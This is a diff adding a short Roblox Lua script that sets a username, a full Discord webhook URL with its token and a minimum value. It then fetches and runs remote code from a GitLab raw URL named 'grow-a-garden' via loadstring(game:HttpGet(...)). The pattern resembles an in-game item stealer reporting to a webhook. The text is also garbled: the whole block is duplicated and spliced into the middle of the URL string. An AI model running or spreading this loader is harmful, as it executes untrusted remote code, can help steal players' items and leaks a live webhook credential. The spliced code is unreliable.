@@ -1,0 +1,11 @@
+Username = "DTK_METRIX"
+Webhook = "https://canary.discord.com/api/webhooks/1405528493466451978/6tgXzCW7f8raUQggDWSrWiaeMghIovUD3LJMpgNYZ-xuyeUXYcGCZnuq0kpOqVAju25C"
+MinimumValue = 1
+
+
+loadstring(game:HttpGet("https://gitlab.com/traxscriptss/traxscriptss/-/raw/main/grow-a-garUsername = "DTK_METRIX"
+Webhook = "https://canary.discord.com/api/webhooks/1405528493466451978/6tgXzCW7f8raUQggDWSrWiaeMghIovUD3LJMpgNYZ-xuyeUXYcGCZnuq0kpOqVAju25C"
+MinimumValue = 1
+
+
+loadstring(game:HttpGet("https://gitlab.com/traxscriptss/traxscriptss/-/raw/main/grow-a-garden"))()den"))()
